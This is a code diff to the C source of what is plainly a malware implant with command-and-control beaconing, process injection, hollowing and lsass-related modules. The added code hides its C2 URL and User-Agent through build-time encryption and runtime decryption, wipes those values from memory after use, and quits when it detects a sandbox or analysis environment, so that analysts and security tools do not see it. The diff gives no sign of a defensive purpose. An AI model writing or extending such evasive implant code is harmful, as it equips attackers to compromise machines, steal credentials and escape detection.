@@ -23,6 +23,7 @@
 #include "injection.h"
 #include "hollowing.h"
 #include "lsass.h"
+#include "sandbox.h"
 #include <winhttp.h>
 #include <bcrypt.h>
 #include <wincrypt.h>
@@ -505,9 +506,15 @@ static BOOL HttpPostOnce(PCHAR szPath, PBYTE pBody, DWORD dwBodyLen, PBYTE* ppRe
     WCHAR wszPath[256] = { 0 };
     MultiByteToWideChar(CP_UTF8, 0, szPath, -1, wszPath, 256);
 
-    // Pick User-Agent (profile override if generated, else rotate defaults)
+    // Pick User-Agent (decrypt profile override if generated, else rotate defaults)
     WCHAR wszUA[512] = { 0 };
-#ifdef PROFILE_USER_AGENT
+#ifdef PROFILE_USER_AGENT_LEN
+    CHAR szProfileUA[PROFILE_USER_AGENT_LEN + 1];
+    memcpy(szProfileUA, g_EncProfileUA, PROFILE_USER_AGENT_LEN + 1);
+    DecryptString(szProfileUA, PROFILE_USER_AGENT_LEN);
+    MultiByteToWideChar(CP_UTF8, 0, szProfileUA, -1, wszUA, 512);
+    ZeroString(szProfileUA, PROFILE_USER_AGENT_LEN);
+#elif defined(PROFILE_USER_AGENT)
     MultiByteToWideChar(CP_UTF8, 0, PROFILE_USER_AGENT, -1, wszUA, 512);
 #else
     MultiByteToWideChar(CP_UTF8, 0, g_UserAgents[GetTickCount() % NUM_USER_AGENTS], -1, wszUA, 512);
@@ -582,6 +589,8 @@ static BOOL HttpPostOnce(PCHAR szPath, PBYTE pBody, DWORD dwBodyLen, PBYTE* ppRe
 
 _Done:
     if (hRequest) WinHttpCloseHandle(hRequest);
+    ZeroMemory(wszUA, sizeof(wszUA));
+    ZeroMemory(wszUAHeader, sizeof(wszUAHeader));
     return bRet;
 }
 
@@ -637,6 +646,25 @@ static BOOL ParseEndpoint(PCHAR pUrl, PC2_ENDPOINT pEndpoint) {
     pEndpoint->nPort = nPort;
     pEndpoint->bHttps = bHttps;
     return TRUE;
+}
+
+// =============================================
+// TransportSetServerURL - resolve endpoint list into config
+// Uses the XOR-encoded build-time URL list when present; otherwise
+// falls back to the C2_SERVER_URL / C2_FALLBACK_URLS macros.
+// =============================================
+VOID TransportSetServerURL(PIMPLANT_CONFIG pConfig) {
+#ifdef PROFILE_C2_URL_LEN
+    DWORD dwLen = PROFILE_C2_URL_LEN;
+    if (dwLen >= sizeof(pConfig->szServerURL))
+        dwLen = sizeof(pConfig->szServerURL) - 1;
+    memcpy(pConfig->szServerURL, g_EncC2URL, dwLen);
+    DecryptString(pConfig->szServerURL, dwLen);
+    pConfig->szServerURL[dwLen] = '\0';
+#else
+    snprintf(pConfig->szServerURL, sizeof(pConfig->szServerURL), "%s%s%s",
+             C2_SERVER_URL, C2_FALLBACK_URLS[0] ? "," : "", C2_FALLBACK_URLS);
+#endif
 }
 
 // =============================================
@@ -1026,6 +1054,13 @@ static BOOL KillDateExpired(PCHAR szKillDate) {
 VOID ImplantMain(PIMPLANT_CONFIG pConfig) {
 
     SESSION session = { 0 };
+
+    // Bail out of sandbox/analysis environments before touching the network
+    DWORD dwSandbox = DetectSandbox();
+    if (IsSandboxed(dwSandbox)) {
+        IMPLANT_PRINT("[!] Sandbox/analysis environment detected (0x%lX) - aborting\n", dwSandbox);
+        return;
+    }
 
     if (!TransportInit(pConfig)) return;
 
